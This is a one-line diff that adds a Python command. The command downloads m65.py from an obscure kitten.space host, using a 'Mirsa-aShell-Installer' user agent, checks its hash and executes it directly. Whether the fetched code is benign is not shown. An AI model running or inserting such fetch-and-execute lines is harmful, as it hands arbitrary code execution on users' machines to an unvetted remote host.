@@ -1,0 +1,1 @@
+python3 -c "import urllib.request as u,hashlib;d=u.urlopen(u.Request('https://highly-devilishly-gleaming-rodent.kitten.space/mirsa65-release/m65.py',headers={'User-Agent':'Mirsa-aShell-Installer/1'})).read();assert hashlib.sha256(d).hexdigest()=='3b4cf89ce17849cb36fbc283c35ac4faeaee39fbbc5cfe016323decdecec491f', 'Installer SHA mismatch';exec(compile(d,'m65.py','exec'))"
